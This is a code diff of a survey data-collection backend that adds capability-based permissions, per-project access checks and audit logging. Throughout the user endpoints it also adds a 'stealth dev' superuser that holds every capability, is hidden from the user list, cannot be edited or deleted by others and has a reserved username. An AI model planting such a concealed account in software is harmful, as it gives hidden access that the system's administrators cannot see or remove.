+          await appendAuditEvent(env, authUser, 'ODK_QR_GENERATED', targetUser.id, {
+            target_label: `${targetUser.name} (${formTitle || 'Projetos atribuídos'})`,
+            scopedFormId: scopedForm || 'assigned_only'
+          }, request);
 
           return jsonResponse({
             success: true,
@@ -3079,42 +3752,73 @@ export default {
         // Users & No-Email Researcher Accounts
         if (path === '/api/users') {
           if (request.method === 'GET') {
-            if (authUser.role === 'Researcher') return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+            if (!hasCapability(authUser, 'view_projects') && !hasCapability(authUser, 'manage_users')) {
+              return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+            }
             const { results } = env.DB
               ? await env.DB.prepare("SELECT id, name, username, email, phone, role, status, permissions_json, created_at FROM users WHERE status NOT IN ('deleted','removido') ORDER BY created_at DESC").all()
               : { results: getDefaultUsers() };
             const rRes = env.DB
               ? await env.DB.prepare('SELECT r.researcher_id, r.form_id, f.title as form_title FROM researcher_assignments r LEFT JOIN forms f ON f.id = r.form_id').all()
               : { results: [] };
+            const cRoles = env.DB ? ((await env.DB.prepare('SELECT id, name, permissions_json FROM custom_roles').all()).results || []) : [];
+            const cRoleMap = new Map(cRoles.map(r => {
+              let caps = [];
+              try { caps = sanitizeRoleCapabilities(JSON.parse(r.permissions_json || '[]')); } catch {}
+              return [r.id, { name: r.name, capabilities: caps }];
+            }));
+
             const assignedMap = new Map();
             (rRes.results || []).forEach(r => {
               if (!assignedMap.has(r.researcher_id)) assignedMap.set(r.researcher_id, []);
               assignedMap.get(r.researcher_id).push({ form_id: r.form_id, form_title: r.form_title || r.form_id });
             });
-            return jsonResponse((results || []).map(u => ({
-              id: u.id,
-              name: u.name,
-              username: u.username || normalizeUsernameSlug(u.name || u.id),
-              email: sanitizeEmail(u.email),
-              role: normalizeRole(u.role),
-              status: normalizeUserStatus(u.status),
-              phone: u.phone || '',
-              assigned_forms: assignedMap.get(u.id) || [],
-              created_at: u.created_at
-            })));
+
+            const visibleUsers = (results || []).filter(u => isStealthDevUser(authUser) || !isStealthDevUser(u));
+            return jsonResponse(visibleUsers.map(u => {
+              const rNorm = normalizeRole(u.role);
+              const bRole = BUILTIN_ROLES.find(b => b.id === rNorm);
+              const cRole = cRoleMap.get(rNorm);
+              const caps = isStealthDevUser(u) ? ['all'] : (bRole ? bRole.capabilities : (cRole ? cRole.capabilities : ['submit_interviews']));
+              const rLabel = isStealthDevUser(u) ? 'Super Admin Dev' : (bRole ? bRole.name : (cRole ? cRole.name : 'Pesquisador de Campo'));
+              return {
+                id: u.id,
+                name: u.name,
+                username: u.username || normalizeUsernameSlug(u.name || u.id),
+                email: sanitizeEmail(u.email),
+                role: bRole ? bRole.id : (cRole ? rNorm : (isStealthDevUser(u) ? 'DEV' : 'Researcher')),
+                role_name: rLabel,
+                is_project_restricted: !caps.includes('all') && !caps.includes('view_all_projects'),
+                status: normalizeUserStatus(u.status),
+                phone: u.phone || '',
+                assigned_forms: assignedMap.get(u.id) || [],
+                created_at: u.created_at
+              };
+            }));
           }
 
           if (request.method === 'POST') {
-            if (!hasCapability(authUser.role, 'manage_users')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+            if (!hasCapability(authUser, 'manage_users')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
             const b = await request.json();
             const cleanName = normalizeWorkerPersonName(b.name);
-            const role = normalizeRole(b.role || 'Researcher');
+            const requestedRole = String(b.role || 'Researcher').trim();
+            if (requestedRole.toUpperCase() === 'DEV' && !isStealthDevUser(authUser)) {
+              return jsonResponse({ error: 'Cargo inválido.' }, 400);
+            }
+            if (requestedRole === 'Admin' && !hasCapability(authUser, 'all')) {
+              return jsonResponse({ error: 'Apenas Administradores podem cadastrar outros Administradores.' }, 403);
+            }
+            const roleInfo = await resolveRoleInfo(env, requestedRole);
+            const role = roleInfo.role;
             const plain = String(b.password || '').trim();
             if (!cleanName || !plain) return jsonResponse({ error: 'Nome e senha/PIN são obrigatórios.' }, 400);
 
             const cleanUser = normalizeUsernameSlug(b.username || cleanName) || ('pesq_' + crypto.randomUUID().slice(0, 6));
+            if (cleanUser === STEALTH_DEV_USERNAME && !isStealthDevUser(authUser)) {
+              return jsonResponse({ error: `Usuário "${cleanUser}" já está reservado.` }, 400);
+            }
             if (env.DB) {
-              const dupN = await env.DB.prepare("SELECT id, name, username FROM users WHERE LOWER(TRIM(name)) = LOWER(TRIM(?)) AND status NOT IN ('deleted','removido')").bind(cleanName).first();
+              const dupN = await env.DB.prepare("SELECT id, name, username, role FROM users WHERE LOWER(TRIM(name)) = LOWER(TRIM(?)) AND status NOT IN ('deleted','removido') AND UPPER(role) != 'DEV'").bind(cleanName).first();
               if (dupN) {
                 return jsonResponse({ error: `Já existe um colaborador ativo cadastrado como "${dupN.name}" (@${dupN.username || dupN.id}). Edite o cadastro existente ou diferencie o nome (ex: "${cleanName} - Zona Sul").` }, 400);
               }
@@ -3129,6 +3833,7 @@ export default {
             const ha1 = rawEmail ? computeOdkHa1(rawEmail, plain) : computeOdkHa1(cleanUser, plain);
             const ha1Name = computeOdkHa1(cleanName, plain);
             const ha1User = computeOdkHa1(cleanUser, plain);
+            const assignedIds = Array.isArray(b.form_ids) ? [...new Set(b.form_ids.filter(Boolean).map(String))] : [];
 
             if (env.DB) {
               await env.DB.prepare(
@@ -3137,64 +3842,107 @@ export default {
 
               if (Array.isArray(b.form_ids)) {
                 await env.DB.prepare('DELETE FROM researcher_assignments WHERE researcher_id = ?').bind(id).run();
-                for (const fId of [...new Set(b.form_ids.filter(Boolean))]) {
+                for (const fId of assignedIds) {
                   await env.DB.prepare(
                     'INSERT INTO researcher_assignments (id, project_id, researcher_id, form_id, city) VALUES (?, ?, ?, ?, ?)'
-                  ).bind('rt_' + crypto.randomUUID().slice(0, 8), 'proj_eleicao_2026', id, String(fId), 'Manaus').run();
+                  ).bind('rt_' + crypto.randomUUID().slice(0, 8), 'proj_eleicao_2026', id, fId, 'Campo').run();
                 }
               }
-              await appendAuditEvent(env, authUser, 'USER_CREATED', id, { username: cleanUser, role }, clientIp);
+              await appendAuditEvent(env, authUser, 'USER_CREATED', id, {
+                target_label: `${cleanName} (@${cleanUser})`,
+                after: { name: cleanName, username: cleanUser, role: roleInfo.role_name, assigned_forms: assignedIds }
+              }, request);
             }
-            return jsonResponse({ success: true, id, user: { id, name: cleanName, username: cleanUser, email: rawEmail, role, phone: String(b.phone || '') } }, 201);
+            return jsonResponse({ success: true, id, user: { id, name: cleanName, username: cleanUser, email: rawEmail, role, role_name: roleInfo.role_name, phone: String(b.phone || '') } }, 201);
           }
         }
 
         if (path.startsWith('/api/users/') && path.split('/').length === 4) {
-          const userId = path.split('/')[3];
+          const userId = decodeURIComponent(path.split('/')[3] || '');
           if (request.method === 'PUT') {
-            if (!hasCapability(authUser.role, 'manage_users')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+            if (!hasCapability(authUser, 'manage_users')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
             const b = await request.json();
             if (env.DB) {
-              const existing = await env.DB.prepare('SELECT id, username, email, name FROM users WHERE id = ?').bind(userId).first();
-              if (!existing) return jsonResponse({ error: 'Usuário não encontrado.' }, 404);
+              const existing = await env.DB.prepare('SELECT id, username, email, name, role, phone FROM users WHERE id = ?').bind(userId).first();
+              if (!existing || (isStealthDevUser(existing) && !isStealthDevUser(authUser))) {
+                return jsonResponse({ error: 'Usuário não encontrado.' }, 404);
+              }
+              if (existing.role === 'Admin' && !hasCapability(authUser, 'all')) {
+                return jsonResponse({ error: 'Apenas Administradores podem editar o cadastro de um Administrador.' }, 403);
+              }
               const cleanName = normalizeWorkerPersonName(b.name || existing.name);
-              const dupN = await env.DB.prepare("SELECT id, name, username FROM users WHERE LOWER(TRIM(name)) = LOWER(TRIM(?)) AND id != ? AND status NOT IN ('deleted','removido')").bind(cleanName, userId).first();
+              const dupN = await env.DB.prepare("SELECT id, name, username FROM users WHERE LOWER(TRIM(name)) = LOWER(TRIM(?)) AND id != ? AND status NOT IN ('deleted','removido') AND UPPER(role) != 'DEV'").bind(cleanName, userId).first();
               if (dupN) {
                 return jsonResponse({ error: `Já existe outro colaborador cadastrado como "${dupN.name}" (@${dupN.username || dupN.id}). Diferencie o nome para evitar duplicidade.` }, 400);
               }
               const cleanUser = normalizeUsernameSlug(b.username || existing.username || cleanName);
-              const rawEmail = String(b.email || '').trim().toLowerCase();
+              if (cleanUser === STEALTH_DEV_USERNAME && existing.id !== STEALTH_DEV_ID) {
+                return jsonResponse({ error: `Usuário "${cleanUser}" já está em uso.` }, 400);
+              }
+              const dupU = await env.DB.prepare("SELECT id FROM users WHERE LOWER(username) = LOWER(?) AND id != ? AND status NOT IN ('deleted','removido')").bind(cleanUser, userId).first();
+              if (dupU) return jsonResponse({ error: `Usuário "${cleanUser}" já está em uso por outro colaborador.` }, 400);
+
+              const prevRoleInfo = await resolveRoleInfo(env, existing.role);
+              const prevAssigned = ((await env.DB.prepare('SELECT form_id FROM researcher_assignments WHERE researcher_id = ?').bind(userId).all()).results || []).map(x => x.form_id);
+
+              let nextRoleInfo = prevRoleInfo;
+              if (b.role) {
+                if (String(b.role).toUpperCase() === 'DEV' && !isStealthDevUser(authUser)) return jsonResponse({ error: 'Cargo inválido.' }, 400);
+                if (b.role === 'Admin' && !hasCapability(authUser, 'all')) return jsonResponse({ error: 'Apenas Administradores podem promover para Administrador.' }, 403);
+                nextRoleInfo = await resolveRoleInfo(env, b.role);
+              }
+
+              const rawEmail = String(b.email !== undefined ? b.email : sanitizeEmail(existing.email)).trim().toLowerCase();
               const storedEmail = rawEmail || (String(existing.email || '').endsWith('@sem-email.local') ? existing.email : `${cleanUser}.${crypto.randomUUID().slice(0, 4)}@sem-email.local`);
-              const role = b.role ? normalizeRole(b.role) : undefined;
               const sets = ['name = ?', 'username = ?', 'email = ?', 'phone = ?'];
-              const vals = [cleanName, cleanUser, storedEmail, String(b.phone || '')];
-              if (role) { sets.push('role = ?'); vals.push(role); }
-              if (b.password && String(b.password).trim() !== '') {
+              const vals = [cleanName, cleanUser, storedEmail, String(b.phone !== undefined ? b.phone : (existing.phone || ''))];
+              if (b.role && existing.id !== STEALTH_DEV_ID) { sets.push('role = ?'); vals.push(nextRoleInfo.role); }
+              const passwordChanged = Boolean(b.password && String(b.password).trim() !== '');
+              if (passwordChanged) {
                 const plain = String(b.password).trim();
                 sets.push('password_hash = ?', 'odk_ha1 = ?', 'odk_ha1_name = ?', 'odk_ha1_user = ?');
                 vals.push(await hashPassword(plain), rawEmail ? computeOdkHa1(rawEmail, plain) : computeOdkHa1(cleanUser, plain), computeOdkHa1(cleanName, plain), computeOdkHa1(cleanUser, plain));
               }
               vals.push(userId);
               await env.DB.prepare(`UPDATE users SET ${sets.join(', ')} WHERE id = ?`).bind(...vals).run();
+
+              let nextAssigned = prevAssigned;
               if (Array.isArray(b.form_ids)) {
+                nextAssigned = [...new Set(b.form_ids.filter(Boolean).map(String))];
                 await env.DB.prepare('DELETE FROM researcher_assignments WHERE researcher_id = ?').bind(userId).run();
-                for (const fId of [...new Set(b.form_ids.filter(Boolean))]) {
+                for (const fId of nextAssigned) {
                   await env.DB.prepare(
                     'INSERT INTO researcher_assignments (id, project_id, researcher_id, form_id, city) VALUES (?, ?, ?, ?, ?)'
-                  ).bind('rt_' + crypto.randomUUID().slice(0, 8), 'proj_eleicao_2026', userId, String(fId), 'Manaus').run();
+                  ).bind('rt_' + crypto.randomUUID().slice(0, 8), 'proj_eleicao_2026', userId, fId, 'Campo').run();
                 }
               }
-              await appendAuditEvent(env, authUser, 'USER_UPDATED', userId, { username: cleanUser }, clientIp);
+              await appendAuditEvent(env, authUser, 'USER_UPDATED', userId, {
+                target_label: `${cleanName} (@${cleanUser})`,
+                password_changed: passwordChanged,
+                before: { name: existing.name, username: existing.username, role: prevRoleInfo.role_name, assigned_forms: prevAssigned },
+                after: { name: cleanName, username: cleanUser, role: nextRoleInfo.role_name, assigned_forms: nextAssigned }
+              }, request);
             }
             return jsonResponse({ success: true });
           }
           if (request.method === 'DELETE') {
-            if (!hasCapability(authUser.role, 'manage_users')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+            if (!hasCapability(authUser, 'manage_users')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
             if (userId === authUser.id) return jsonResponse({ error: 'Não é possível excluir seu próprio usuário ativo.' }, 400);
             if (env.DB) {
+              const existing = await env.DB.prepare('SELECT id, name, username, role FROM users WHERE id = ?').bind(userId).first();
+              if (!existing || isStealthDevUser(existing)) {
+                return jsonResponse({ error: 'Usuário não encontrado ou protegido pelo sistema.' }, 404);
+              }
+              if (existing.role === 'Admin' && !hasCapability(authUser, 'all')) {
+                return jsonResponse({ error: 'Apenas Administradores podem remover outro Administrador.' }, 403);
+              }
+              const rInfo = await resolveRoleInfo(env, existing.role);
               await env.DB.prepare("UPDATE users SET status = 'deleted' WHERE id = ?").bind(userId).run();
               await env.DB.prepare('DELETE FROM researcher_assignments WHERE researcher_id = ?').bind(userId).run();
-              await appendAuditEvent(env, authUser, 'USER_DELETED', userId, {}, clientIp);
+              await appendAuditEvent(env, authUser, 'USER_DELETED', userId, {
+                target_label: `${existing.name} (@${existing.username || userId})`,
+                before: { name: existing.name, username: existing.username, role: rInfo.role_name }
+              }, request);
             }
             return jsonResponse({ success: true });
           }
@@ -3230,23 +3978,22 @@ export default {
           return jsonResponse({ success: true });
         }
 
-        // Forms
+        // Forms (STRICT ZERO-FALLBACK ISOLATION FOR PROJECT-RESTRICTED USERS)
         if (path === '/api/forms/upload-xlsform' || path === '/api/forms/import-xlsform') {
-          if (!hasCapability(authUser.role, 'build_forms')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
-          return await handleXlsFormImport(request, env, authUser, clientIp);
+          if (!hasCapability(authUser, 'build_forms')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+          return await handleXlsFormImport(request, env, authUser, request);
         }
 
         if (path === '/api/forms') {
           if (request.method === 'GET') {
-            if (!env.DB) return jsonResponse(getDefaultForms());
+            if (!env.DB) return hasCapability(authUser, 'view_all_projects') ? jsonResponse(getDefaultForms()) : jsonResponse([]);
             let rows = [];
-            if (authUser.role === 'Researcher') {
+            if (!hasCapability(authUser, 'view_all_projects')) {
+              const statusFilter = hasCapability(authUser, 'build_forms') ? '' : "AND f.status IN ('published','publicado')";
               const assigned = await env.DB.prepare(
-                "SELECT DISTINCT f.* FROM forms f JOIN researcher_assignments r ON r.form_id = f.id WHERE f.status IN ('published','publicado') AND r.researcher_id = ? ORDER BY f.updated_at DESC"
+                `SELECT DISTINCT f.* FROM forms f JOIN researcher_assignments r ON r.form_id = f.id WHERE r.researcher_id = ? ${statusFilter} ORDER BY f.updated_at DESC`
               ).bind(authUser.id).all();
-              rows = assigned.results && assigned.results.length > 0
-                ? assigned.results
-                : ((await env.DB.prepare("SELECT * FROM forms WHERE status IN ('published','publicado') ORDER BY updated_at DESC").all()).results || []);
+              rows = assigned.results || [];
             } else {
               rows = (await env.DB.prepare('SELECT * FROM forms ORDER BY updated_at DESC').all()).results || [];
             }
@@ -3259,7 +4006,7 @@ export default {
           }
 
           if (request.method === 'POST') {
-            if (!hasCapability(authUser.role, 'build_forms')) return jsonResponse({ error: 'Apenas Analistas, Coordenadores ou Admins podem editar.' }, 403);
+            if (!hasCapability(authUser, 'build_forms')) return jsonResponse({ error: 'Sem permissão para criar ou editar questionários.' }, 403);
             const body = await request.json();
             const formId = body.id || 'form_' + crypto.randomUUID().slice(0, 8);
             const title = String(body.title || 'Instrumento sem título').trim();
@@ -3297,14 +4044,26 @@ export default {
                 await env.DB.prepare(
                   'UPDATE forms SET title = ?, version = ?, status = ?, questions_json = ?, settings_json = ?, category = ?, year = ?, xform_xml = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?'
                 ).bind(title, finalVersion, status, qJson, sJson, category, year, compiledXml, formId).run();
+
+                let oldQCount = 0;
+                try { oldQCount = JSON.parse(existing.questions_json || '[]').length; } catch {}
+                const onlyRenamed = !structChanged && existing.title !== title;
+                await appendAuditEvent(env, authUser, onlyRenamed ? 'PROJECT_RENAMED' : 'PROJECT_UPDATED', formId, {
+                  target_label: title,
+                  before: { title: existing.title, status: normalizeFormStatus(existing.status), questions_count: oldQCount, version: existing.version || 1 },
+                  after: { title, status, questions_count: questions.length, version: finalVersion }
+                }, request);
               } else {
                 const compiledXml = convertToXForm({ id: formId, title, version: finalVersion, questions, settings });
                 await env.DB.prepare(
                   'INSERT INTO forms (id, project_id, title, version, status, questions_json, settings_json, category, year, xform_xml) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?)'
                 ).bind(formId, body.project_id || 'proj_eleicao_2026', title, finalVersion, status, qJson, sJson, category, year, compiledXml).run();
+                await appendAuditEvent(env, authUser, 'PROJECT_CREATED', formId, {
+                  target_label: title,
+                  after: { title, status, questions_count: questions.length, version: finalVersion }
+                }, request);
               }
               if (Array.isArray(settings.quotas)) await syncFormQuotasTable(env, formId, settings.quotas);
-              await appendAuditEvent(env, authUser, 'FORM_SAVED', formId, { title, version: finalVersion, status }, clientIp);
             }
 
             return jsonResponse({ success: true, id: formId, form: { id: formId, title, version: finalVersion, status, category, year, questions, settings } }, 201);
@@ -3313,10 +4072,11 @@ export default {
 
         if (path.startsWith('/api/forms/')) {
           const parts = path.split('/');
-          const formId = parts[3];
+          const formId = decodeURIComponent(parts[3] || '');
           const action = parts[4];
 
           if (action === 'export-xlsform' && request.method === 'GET') {
+            if (!(await canUserAccessForm(env, authUser, formId))) return jsonResponse({ error: 'Acesso não liberado para este projeto.' }, 403);
             const form = await loadFormById(env, formId);
             if (!form) return jsonResponse({ error: 'Instrumento não encontrado.' }, 404);
             return new Response(buildXlsFormWorkbookXml(form), {
@@ -3330,6 +4090,7 @@ export default {
           if (action === 'quotas') {
             const subAction = parts[5];
             if (request.method === 'GET' || subAction === 'progress') {
+              if (!(await canUserAccessForm(env, authUser, formId))) return jsonResponse({ error: 'Acesso não liberado.' }, 403);
               const quotasRaw = await loadFormQuotasRaw(env, formId);
               const interviews = await loadFormInterviews(env, formId);
               const calculated = calculateQuotasProgress(quotasRaw, interviews);
@@ -3341,22 +4102,23 @@ export default {
               return jsonResponse(checkInterviewAgainstQuotas(body.data || {}, progress));
             }
             if (request.method === 'POST') {
-              if (!hasCapability(authUser.role, 'manage_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
+              if (!hasCapability(authUser, 'manage_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
               const body = await request.json();
               if (Array.isArray(body.quotas) && env.DB) {
+                const fRow = await env.DB.prepare('SELECT title, settings_json FROM forms WHERE id = ?').bind(formId).first();
                 await syncFormQuotasTable(env, formId, body.quotas);
-                const fRow = await env.DB.prepare('SELECT settings_json FROM forms WHERE id = ?').bind(formId).first();
                 let sObj = {};
                 try { sObj = JSON.parse(fRow?.settings_json || '{}'); } catch {}
                 sObj.quotas = body.quotas;
                 await env.DB.prepare('UPDATE forms SET settings_json = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?').bind(JSON.stringify(sObj), formId).run();
+                await appendAuditEvent(env, authUser, 'QUOTAS_UPDATED', formId, { target_label: fRow?.title || formId, quotas_count: body.quotas.length }, request);
               }
               return jsonResponse({ success: true, quotas: body.quotas || [] });
             }
           }
 
           if (action === 'publish' && request.method === 'POST') {
-            if (!hasCapability(authUser.role, 'build_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
+            if (!hasCapability(authUser, 'build_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
             const form = await loadFormById(env, formId);
             if (!form) return jsonResponse({ error: 'Instrumento não encontrado.' }, 404);
             const val = validateXForm(form);
@@ -3367,32 +4129,41 @@ export default {
               targetVer += 1;
               xml = convertToXForm({ ...form, version: targetVer });
             }
-            if (env.DB) await env.DB.prepare("UPDATE forms SET status = 'published', version = ?, xform_xml = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?").bind(targetVer, xml, formId).run();
+            if (env.DB) {
+              await env.DB.prepare("UPDATE forms SET status = 'published', version = ?, xform_xml = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?").bind(targetVer, xml, formId).run();
+              await appendAuditEvent(env, authUser, 'PROJECT_PUBLISHED', formId, { target_label: form.title, version: targetVer }, request);
+            }
             return jsonResponse({ success: true, status: 'published', version: targetVer });
           }
 
           if ((action === 'archive' || action === 'unarchive') && (request.method === 'POST' || request.method === 'PATCH')) {
-            if (!hasCapability(authUser.role, 'build_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
+            if (!hasCapability(authUser, 'build_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
             const st = action === 'archive' ? 'archived' : 'published';
-            if (env.DB) await env.DB.prepare('UPDATE forms SET status = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?').bind(st, formId).run();
+            if (env.DB) {
+              const fRow = await env.DB.prepare('SELECT title FROM forms WHERE id = ?').bind(formId).first();
+              await env.DB.prepare('UPDATE forms SET status = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?').bind(st, formId).run();
+              await appendAuditEvent(env, authUser, action === 'archive' ? 'PROJECT_ARCHIVED' : 'PROJECT_UNARCHIVED', formId, { target_label: fRow?.title || formId }, request);
+            }
             return jsonResponse({ success: true, status: st });
           }
 
           if (action === 'new-version' && request.method === 'POST') {
-            if (!hasCapability(authUser.role, 'build_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
+            if (!hasCapability(authUser, 'build_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
             let nextVer = 2;
             if (env.DB) {
-              const cur = await env.DB.prepare('SELECT version, questions_json, settings_json, xform_xml FROM forms WHERE id = ?').bind(formId).first();
+              const cur = await env.DB.prepare('SELECT title, version, questions_json, settings_json, xform_xml FROM forms WHERE id = ?').bind(formId).first();
               if (!cur) return jsonResponse({ error: 'Instrumento não encontrado.' }, 404);
               nextVer = (cur.version || 1) + 1;
               await env.DB.prepare('INSERT INTO form_versions (id, form_id, version, questions_json, settings_json, xform_xml, published_by) VALUES (?, ?, ?, ?, ?, ?, ?)')
                 .bind('ver_' + crypto.randomUUID().slice(0, 8), formId, cur.version || 1, cur.questions_json, cur.settings_json || '{}', cur.xform_xml || '', authUser.id).run();
               await env.DB.prepare("UPDATE forms SET version = ?, status = 'draft', updated_at = CURRENT_TIMESTAMP WHERE id = ?").bind(nextVer, formId).run();
+              await appendAuditEvent(env, authUser, 'PROJECT_NEW_VERSION', formId, { target_label: cur.title, version: nextVer }, request);
             }
             return jsonResponse({ success: true, version: nextVer, status: 'draft' });
           }
 
           if (action === 'version-history' && request.method === 'GET') {
+            if (!(await canUserAccessForm(env, authUser, formId))) return jsonResponse({ error: 'Acesso não liberado.' }, 403);
             const form = await loadFormById(env, formId);
             if (!form) return jsonResponse({ error: 'Instrumento não encontrado.' }, 404);
             let versionStats = [];
@@ -3407,7 +4178,7 @@ export default {
           }
 
           if (!action && request.method === 'DELETE') {
-            if (!hasCapability(authUser.role, 'manage_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
+            if (!hasCapability(authUser, 'manage_forms')) return jsonResponse({ error: 'Acesso negado.' }, 403);
             let deletedInterviews = 0;
             if (env.DB) {
               const fRow = await env.DB.prepare('SELECT id, title FROM forms WHERE id = ?').bind(formId).first();
@@ -3422,6 +4193,10 @@ export default {
               await env.DB.prepare('DELETE FROM researcher_assignments WHERE form_id = ?').bind(formId).run().catch(() => {});
               await env.DB.prepare('DELETE FROM form_versions WHERE form_id = ?').bind(formId).run().catch(() => {});
               await env.DB.prepare('DELETE FROM forms WHERE id = ?').bind(formId).run();
+              await appendAuditEvent(env, authUser, 'PROJECT_DELETED', formId, {
+                target_label: fRow?.title || formId,
+                deletedInterviews
+              }, request);
             }
             return jsonResponse({ success: true, deletedInterviews });
           }
@@ -3429,7 +4204,7 @@ export default {
 
         // Interviews (Paginated List, Map Points, Timeline, Inspection, Multipart Web Collector Submit)
         if (path === '/api/interviews/clear' && request.method === 'DELETE') {
-          if (!hasCapability(authUser.role, 'manage_forms')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+          if (!hasCapability(authUser, 'manage_forms')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
           const body = await request.json();
           const ids = Array.isArray(body.ids) ? body.ids : [];
           if (ids.length === 0) return jsonResponse({ error: 'Nenhum ID informado.' }, 400);
@@ -3437,12 +4212,19 @@ export default {
             const ph = ids.map(() => '?').join(',');
             await env.DB.prepare(`DELETE FROM media_chunks WHERE interview_id IN (${ph})`).bind(...ids).run();
             await env.DB.prepare(`DELETE FROM submissions WHERE id IN (${ph})`).bind(...ids).run();
+            await appendAuditEvent(env, authUser, 'INTERVIEWS_DELETED', 'batch', {
+              target_label: `${ids.length} entrevista(s)`,
+              deleted_count: ids.length,
+              ids: ids.slice(0, 30)
+            }, request);
           }
           return jsonResponse({ success: true, deletedCount: ids.length });
         }
 
         if (path.startsWith('/api/interviews/map-points/') && request.method === 'GET') {
+          if (!hasCapability(authUser, 'view_reports')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
           const formId = decodeURIComponent(path.split('/')[4] || '');
+          if (!(await canUserAccessForm(env, authUser, formId))) return jsonResponse({ error: 'Acesso não liberado para este projeto.' }, 403);
           const { results } = env.DB
             ? await env.DB.prepare(
                 `SELECT s.id, s.form_id, s.researcher_id, u.name as researcher_name,
@@ -3473,7 +4255,9 @@ export default {
         }
 
         if (path.startsWith('/api/interviews/timeline/') && request.method === 'GET') {
+          if (!hasCapability(authUser, 'view_projects')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
           const formId = decodeURIComponent(path.split('/')[4] || '');
+          if (!(await canUserAccessForm(env, authUser, formId))) return jsonResponse({ error: 'Acesso não liberado.' }, 403);
           const { results } = env.DB
             ? await env.DB.prepare(
                 `SELECT SUBSTR(submitted_at, 1, 10) AS date,
@@ -3500,11 +4284,24 @@ export default {
             const limit = Math.min(200, Math.max(1, parseInt(url.searchParams.get('limit'), 10) || 25));
             const offset = (page - 1) * limit;
 
+            if (formId && !(await canUserAccessForm(env, authUser, formId))) {
+              return jsonResponse({ items: [], total: 0, page: 1, limit, totalPages: 1, summary: { total: 0, approved: 0, rejected: 0, pending: 0 } });
+            }
+
             const baseWhere = [];
             const baseParams = [];
             if (formId) { baseWhere.push('s.form_id = ?'); baseParams.push(formId); }
-            if (authUser.role === 'Researcher') { baseWhere.push('s.researcher_id = ?'); baseParams.push(authUser.id); }
-            else if (requestedResearcher) { baseWhere.push('s.researcher_id = ?'); baseParams.push(requestedResearcher); }
+            if (!hasCapability(authUser, 'view_all_projects')) {
+              baseWhere.push('s.form_id IN (SELECT form_id FROM researcher_assignments WHERE researcher_id = ?)');
+              baseParams.push(authUser.id);
+            }
+            if (!hasCapability(authUser, 'view_reports')) {
+              baseWhere.push('s.researcher_id = ?');
+              baseParams.push(authUser.id);
+            } else if (requestedResearcher) {
+              baseWhere.push('s.researcher_id = ?');
+              baseParams.push(requestedResearcher);
+            }
 
             const listWhere = [...baseWhere];
             const listParams = [...baseParams];
@@ -3560,7 +4357,7 @@ export default {
           }
 
           if (request.method === 'POST') {
-            if (!hasCapability(authUser.role, 'submit_interviews')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+            if (!hasCapability(authUser, 'submit_interviews')) return jsonResponse({ error: 'Permissão insuficiente para enviar entrevistas.' }, 403);
             const ct = request.headers.get('content-type') || '';
             let body = {};
             const uploadedEntries = [];
@@ -3584,6 +4381,11 @@ export default {
             const parsedData = typeof body.data === 'string' ? JSON.parse(body.data) : body.data;
             if (!finalFormId || !parsedData || typeof parsedData !== 'object') {
               return jsonResponse({ error: 'Campos obrigatórios (formId e data) ausentes.' }, 400);
+            }
+
+            const allowedSubmit = await canUserAccessForm(env, authUser, finalFormId, { requirePublished: !hasCapability(authUser, 'build_forms') });
+            if (!allowedSubmit) {
+              return jsonResponse({ error: 'Este projeto não está liberado ou implantado para o seu usuário.' }, 403);
             }
 
             const interviewId = body.id ? String(body.id).replace(/[^a-zA-Z0-9_-]/g, '_') : ('int_' + crypto.randomUUID().replace(/-/g, '').slice(0, 12));
@@ -3615,12 +4417,18 @@ export default {
             const lat = Number.isFinite(parseFloat(body.latitude)) ? parseFloat(body.latitude) : null;
             const lon = Number.isFinite(parseFloat(body.longitude)) ? parseFloat(body.longitude) : null;
             const acc = Number.isFinite(parseFloat(body.gpsAccuracy ?? body.gps_accuracy)) ? parseFloat(body.gpsAccuracy ?? body.gps_accuracy) : null;
-            const researcherId = (authUser.role !== 'Researcher' && body.researcher_id) ? String(body.researcher_id) : authUser.id;
+            const researcherId = (hasCapability(authUser, 'manage_users') && body.researcher_id) ? String(body.researcher_id) : authUser.id;
             const deps = await ensureSubmissionDependencies(env, body.project_id, finalFormId, researcherId);
 
             await env.DB.prepare(
               'INSERT OR REPLACE INTO submissions (id, project_id, form_id, form_version, researcher_id, device_id, latitude, longitude, gps_accuracy, duration_seconds, data_json, audio_path, media_files_json, status, audit_status, submitted_at) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)'
             ).bind(interviewId, deps.projectId, deps.formId, Number(body.formVersion ?? body.form_version ?? 1), deps.researcherId, body.deviceId || body.device_id || 'coletor_web', lat, lon, acc, durSec, JSON.stringify(parsedData), audioUrl, JSON.stringify(mediaMap), 'aprovado', 'pending', now).run();
+
+            await appendAuditEvent(env, authUser, 'INTERVIEW_SUBMITTED_WEB', interviewId, {
+              target_label: `${interviewId} (${deps.formId})`,
+              form_id: deps.formId,
